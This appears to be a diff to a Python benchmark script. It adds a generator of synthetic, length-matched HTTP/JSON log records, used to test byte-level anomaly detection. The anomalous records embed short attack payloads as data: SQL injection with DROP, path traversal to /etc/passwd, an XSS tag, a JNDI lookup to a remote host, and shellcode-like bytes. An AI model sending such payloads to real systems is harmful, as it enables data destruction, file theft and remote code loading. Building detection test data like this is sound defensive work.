@@ -178,6 +178,44 @@ def make_http_anomaly_logs(n_norm_tr: int = 2000, n_norm_te: int = 400, n_anom_t
     return X_tr, X_te, y_te
 
 
+def make_length_matched_http_anomaly_logs(
+    n_norm_tr: int = 2000, n_norm_te: int = 400, n_anom_te: int = 400, seed: int = 42
+):
+    """Strictly length-matched HTTP/JSON logs (exact 24-byte field replacement so len(doc) AUC ~ 0.50)."""
+    rng = np.random.default_rng(seed)
+    endpoints = ["/api/v1/users", "/api/v1/orders", "/api/v1/items", "/api/v1/health", "/api/v1/metrics"]
+    methods = ["GET", "POST", "PUT"]
+    statuses = [200, 200, 200, 201, 204, 304]
+    regions = ["us-east", "eu-west", "ap-south", "eu-central"]
+    q_prefixes = ["item_lookup_", "user_filter_", "order_check_", "page_cursor_"]
+    injections_24b = [
+        b"' OR 1=1; DROP USERS;-- ",
+        b"/../../../etc/passwd%00a",
+        b"<script>alert(1)</script",
+        b"${jndi:ldap://x.io/exp1}",
+        b"\x90\x90\x90\xcc\xeb\xfe\xde\xad\xbe\xef\xca\xfe\xba\xbe0123456789",
+    ]
+
+    def gen_record(inject: bool) -> bytes:
+        ep = endpoints[int(rng.integers(0, len(endpoints)))]
+        m = methods[int(rng.integers(0, len(methods)))]
+        st = statuses[int(rng.integers(0, len(statuses)))]
+        rg = regions[int(rng.integers(0, len(regions)))]
+        uid = int(rng.integers(100, 999999))
+        ms = int(rng.integers(2, 950))
+        qp = q_prefixes[int(rng.integers(0, len(q_prefixes)))]
+        q_norm = f"{qp}{int(rng.integers(0, 10**12)):012d}".encode("ascii")
+        q_val = injections_24b[int(rng.integers(0, len(injections_24b)))] if inject else q_norm
+        pre = f'{{"ts":"2026-12-24T12:{int(rng.integers(10,59))}:{int(rng.integers(10,59))}Z","method":"{m}","path":"{ep}/{uid}","q":"'.encode("ascii")
+        post = f'","status":{st},"region":"{rg}","ms":{ms}}}'.encode("ascii")
+        return pre + q_val + post
+
+    X_tr = [gen_record(False) for _ in range(n_norm_tr)]
+    X_te = [gen_record(False) for _ in range(n_norm_te)] + [gen_record(True) for _ in range(n_anom_te)]
+    y_te = np.array([0] * n_norm_te + [1] * n_anom_te)
+    return X_tr, X_te, y_te
+
+
 def main() -> None:
     # === 1. REAL 20 Newsgroups Raw Emails (ZERO tokenizer, pure raw UTF-8 bytes!) ===
     print("=== 1. REAL: 20 Newsgroups Raw Emails [PURE RAW BYTES] (N=5851, C=6) ===", flush=True)
